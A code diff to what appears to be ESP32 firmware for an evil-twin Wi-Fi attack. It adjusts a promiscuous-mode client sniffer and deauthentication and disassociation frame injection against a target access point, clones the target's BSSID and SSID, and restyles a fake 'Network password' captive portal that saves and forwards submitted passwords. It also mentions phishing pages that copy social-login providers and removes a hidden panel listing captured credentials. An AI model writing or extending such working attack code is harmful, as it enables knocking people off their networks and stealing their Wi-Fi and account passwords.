@@ -312,6 +312,7 @@ static inline IRAM_ATTR void learnAp(const uint8_t *bssid, uint8_t ch) {
 }
 
 volatile bool gSniffFilter = false;
+volatile bool gLearnProbes = true;
 volatile uint8_t gSniffCh = 6;
 
 void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
@@ -352,7 +353,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
       return;
     }
     if (st == 4) {                                // probe request: learn nearby clients
-      if (!gSniffFilter) return;
+      if (!gSniffFilter || !gLearnProbes) return;
       ap = gSniffAp;                              // assume it belongs to the target
       cl = a2;
     } else if (st == 0 || st == 2) {              // assoc / reassoc request
@@ -390,6 +391,8 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
   }
   portEXIT_CRITICAL_ISR(&gSniffMux);
 }
+
+void setProbeLearning(bool on) { gLearnProbes = on; }
 
 void startClientSniff(bool filter, const uint8_t *ap, uint8_t ch) {
   portENTER_CRITICAL(&gSniffMux);
@@ -656,8 +659,11 @@ void deauthAll(UI &ui) {
   int peak = 0;
 
   while (digitalRead(0) == HIGH) {
+    // Any touch on the status screen stops the portal; the header X also
+    // works, and BOOT exits. Keeping only the header meant the footer's
+    // "TAP = STOP" did nothing.
     if (ui.touch().pressed()) {
-      ui.waitRelease(400);
+      ui.waitRelease(250);
       break;
     }
 
@@ -1278,7 +1284,7 @@ body:before{width:420px;height:420px;background:#8ee3ff;top:-170px;left:-130px}
 body:after{width:390px;height:390px;background:#b9c8ff;bottom:-160px;right:-120px}
 .card{position:relative;z-index:1;width:min(94vw,400px);background:rgba(255,255,255,.93);
 -webkit-backdrop-filter:blur(10px);backdrop-filter:blur(10px);border:1px solid rgba(255,255,255,.75);
-border-radius:22px;padding:0 0 20px;box-shadow:0 30px 70px rgba(13,40,70,.22);overflow:hidden;
+border-radius:22px;padding:0 0 calc(20px + env(safe-area-inset-bottom));box-shadow:0 30px 70px rgba(13,40,70,.22);overflow:hidden;
 animation:rise .5s cubic-bezier(.2,.8,.2,1) both}
 @keyframes rise{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
 .top{height:5px;background:linear-gradient(90deg,#31d3ff,#0a84ff 55%,#7a5cff)}
@@ -1321,6 +1327,12 @@ color:#a3122d;font-size:12px;line-height:1.45;display:%ERRSTYLE%;animation:shake
 .foot{margin-top:18px;padding:0 24px;display:flex;justify-content:space-between;align-items:center;
 color:#90a5b6;font-size:10px;letter-spacing:.06em}
 .dot{width:5px;height:5px;border-radius:50%;background:#2ecc71;display:inline-block;margin-right:5px;vertical-align:1px}
+@media (prefers-color-scheme:dark){:root{--ink:#e7f0f8;--mut:#93a9bc;--line:#243848}
+body{background:#0b1620}body:before{background:#12505f;opacity:.35}body:after{background:#1e2d63;opacity:.4}
+.card{background:rgba(16,28,39,.9);border-color:rgba(80,120,150,.22);box-shadow:0 30px 70px rgba(0,0,0,.55)}
+input{background:#0e1d29;color:#eaf4ff;border-color:#243848}input:focus{background:#112434}
+.lead{color:#93a9bc}.ar{background:#0e2230;border-color:#1e3a4c;color:#a9bfd1}
+.err{background:#2a1218;border-color:#5c2430;color:#ff9bab}}
 @media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
 </style></head><body>
 <div class="card">
@@ -1335,7 +1347,7 @@ color:#90a5b6;font-size:10px;letter-spacing:.06em}
 <form method="POST" action="http://192.168.4.1/login" onsubmit="var b=this.querySelector('button.go');b.classList.add('busy');b.disabled=true;b.querySelector('span').textContent='Connecting...';">
 <label for="p">Network password</label>
 <div class="field">
-<input id="p" name="pass" type="password" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus>
+<input id="p" name="pass" type="password" inputmode="text" enterkeyhint="go" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus>
 <button class="eye" type="button" aria-label="Show password" onclick="var i=document.getElementById('p');var on=i.type==='password';i.type=on?'text':'password';this.classList.toggle('on',on);">
 <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"><path d="M2.2 12S5.6 5.5 12 5.5 21.8 12 21.8 12 18.4 18.5 12 18.5 2.2 12 2.2 12z"/><circle cx="12" cy="12" r="3.1"/></svg>
 </button>
@@ -1394,46 +1406,6 @@ animation:slide 1.5s ease-in-out infinite}
 <div class="note">Finishing network setup...</div>
 <div class="foot">%IP%</div>
 </div></body></html>)HTML";
-
-// Side panel with the live capture list, injected only when the page is
-// opened with ?panel=1 so a visitor who just types the portal address never
-// sees what has already been collected.
-static const char PANEL_HTML[] PROGMEM = R"HTML(
-<style>
-#capp{position:fixed;left:0;right:0;bottom:0;max-height:46vh;background:#07141c;
-border-top:1px solid #16384a;color:#7fe7c4;font:11px/1.5 ui-monospace,Menlo,Consolas,monospace;
-z-index:99;transform:translateY(calc(100% - 40px));transition:transform .22s ease;overflow:hidden;
-box-shadow:0 -8px 24px rgba(0,0,0,.45)}
-#capp.open{transform:none}
-#capp .hd{height:40px;display:flex;align-items:center;gap:10px;padding:0 14px;cursor:pointer;
-letter-spacing:.16em;font-size:10px;color:#3f7d92;border-bottom:1px solid #102a36}
-#capp .hd b{color:#7fe7c4;font-size:12px}
-#capp .hd .tg{margin-left:auto;color:#ffcf6b;letter-spacing:.1em}
-#capp .bd{max-height:calc(46vh - 40px);overflow:auto;padding:6px 14px 14px}
-#capp .row{border-bottom:1px solid #102a36;padding:6px 0}
-#capp b{display:block;color:#bff5e2;font-weight:600;word-break:break-all}
-#capp span{color:#ffcf6b;word-break:break-all}
-#capp i{color:#2d5a6b;font-style:normal}
-@media(min-width:1100px){#capp{left:auto;top:0;bottom:0;width:250px;max-height:none;
-border-top:0;border-left:1px solid #16384a;transform:none;box-shadow:none}
-#capp .hd{cursor:default}#capp .hd .tg{display:none}
-#capp .bd{max-height:none;height:calc(100% - 40px)}}
-</style>
-<aside id="capp"><div class="hd" onclick="this.parentNode.classList.toggle('open')">
-CAPTURED <b id="capn">0</b><span class="tg">TAP</span></div>
-<div class="bd" id="capl"><i>listening</i></div></aside>
-<script>
-function esc(s){return String(s).replace(/[&<>"]/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]})}
-function pollCap(){
-  fetch('/api/captured').then(function(r){return r.json()}).then(function(d){
-    document.getElementById('capn').textContent=d.n;
-    var h='';
-    for(var i=0;i<d.items.length;i++){h+='<div class="row"><b>'+esc(d.items[i].s)+'</b><span>'+esc(d.items[i].p)+'</span></div>'}
-    document.getElementById('capl').innerHTML=h||'<i>listening</i>';
-  }).catch(function(){});
-}
-pollCap();setInterval(pollCap,2500);
-</script>)HTML";
 
 // ---------------------------------------------------------------------------
 // Social-login portal pages. Each provider gets its real layout, colors,
@@ -1955,6 +1927,7 @@ void portalTest(UI &ui) {
       // Same look on screen, a separate profile to the phone, no key fight.
       if (apSsid.length() > 31) apSsid = apSsid.substring(0, 31);
       apSsid += "_";
+      shownSsid = apSsid;
       Serial.println("[PORTAL] bssid refused - falling back to suffixed SSID");
     }
     Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
@@ -2140,7 +2113,9 @@ void portalTest(UI &ui) {
       hits++;
       noteCred(shownSsid, pass);
       saveCred(shownSsid, pass);
+#ifdef CYD_DEBUG
       Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
+#endif
       sendCaptured("", pass);
     });
   }
@@ -2232,7 +2207,9 @@ void portalTest(UI &ui) {
       hits++;
       noteCred(shownSsid, pass);
       saveCred(shownSsid, pass);
+#ifdef CYD_DEBUG
       Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
+#endif
       sendCaptured("", pass);
       return;
     }
@@ -2249,7 +2226,8 @@ void portalTest(UI &ui) {
 
   if (doDeauth) {
     // Listen on the channel the softAP already owns; no hopping, no retune.
-    startClientSniff(true, target.bssid, target.ch);
+    startClientSniff(true, target.bssid, channel);
+    setProbeLearning(false);
   }
   uint16_t seq = 0;
   uint32_t lastDisassoc = 0;
@@ -2304,9 +2282,10 @@ void portalTest(UI &ui) {
     }
 
     // Unicast first, broadcast only as a fallback while nobody has joined.
-    if (doDeauth && !kickQuiet && mode == 0 && millis() - lastDisassoc >= 220) {
+    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 220) {
       lastDisassoc = millis();
-      if (kickLearned(seq, target.bssid, 12) == 0 && joined == 0) {
+      int kicked = kickLearned(seq, target.bssid, 12);
+      if (mode == 0 && kicked == 0 && joined == 0) {
         uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
                          0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
         memcpy(f + 10, target.bssid, 6);
@@ -2432,6 +2411,7 @@ void portalTest(UI &ui) {
     delay(2);
   }
 
+  setProbeLearning(true);
   if (doDeauth) stopClientSniff();
   server.stop();
   dns.stop();
